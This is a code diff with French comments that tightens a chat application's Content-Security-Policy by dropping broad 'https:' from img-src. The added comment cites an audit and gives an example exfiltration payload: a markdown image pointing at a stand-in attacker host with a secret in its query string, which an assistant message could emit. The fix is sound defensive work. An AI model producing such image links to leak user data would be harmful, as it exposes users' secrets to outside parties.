@@ -642,10 +642,16 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     //   script change, recalculer : sha256(contenu entre <script>…</script>) base64.
     // - connect-src : 'https:' large RETIRÉ (le front ne fait que du fetch self + WebSocket
     //   same-origin) → réduit le canal d'exfil en cas de XSS.
+    // - img-src : 'https:' large RETIRÉ pour la même raison (audit 2026-08-21). Un message
+    //   assistant contenant ![](https://attaquant/?x=secret) est rendu en <img> par
+    //   ChatThread.tsx (react-markdown, aucun override `img`, aucune sanitization) et la
+    //   requête sortante exfiltre. Vérifié avant retrait : le front ne charge AUCUNE image
+    //   distante (les 41 icon_url du catalogue sont des emoji, icônes/manifest/médias
+    //   sont en 'self'). 'data:' et 'blob:' conservés : ils n'émettent aucune requête.
     // - style-src 'unsafe-inline' CONSERVÉ volontairement (le retirer casserait les styles inline).
     reply.header(
       "Content-Security-Policy",
-      "default-src 'self'; script-src 'self' 'sha256-yByn3upImwbec4fUkXA7dRZiLYHrDisBxBCHq4kYG5A='; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob: https:; font-src 'self' data:; connect-src 'self' wss:; frame-ancestors 'none'; base-uri 'self'; form-action 'self'",
+      "default-src 'self'; script-src 'self' 'sha256-yByn3upImwbec4fUkXA7dRZiLYHrDisBxBCHq4kYG5A='; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; font-src 'self' data:; connect-src 'self' wss:; frame-ancestors 'none'; base-uri 'self'; form-action 'self'",
     );
     reply.header("Strict-Transport-Security", "max-age=31536000; includeSubDomains; preload");
     reply.header("X-Frame-Options", "DENY");
